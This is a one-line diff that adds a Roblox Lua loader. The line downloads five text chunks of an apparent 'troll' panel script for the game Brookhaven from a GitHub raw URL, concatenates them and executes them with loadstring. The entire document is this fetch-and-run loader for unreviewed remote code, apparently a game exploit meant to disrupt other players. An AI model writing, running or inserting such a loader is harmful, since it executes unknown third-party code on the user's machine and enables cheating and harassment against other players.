@@ -1,0 +1,1 @@
+local p={} for i=1,5 do p[i]=game:HttpGet("https://raw.githubusercontent.com/mafioso09876567890-bot/painel-abraco-brookhaven/230e537c410797750d4d9477bc90c4340ec0c7e9/keller_troll_v1_parte_"..i..".txt") end loadstring(table.concat(p))()
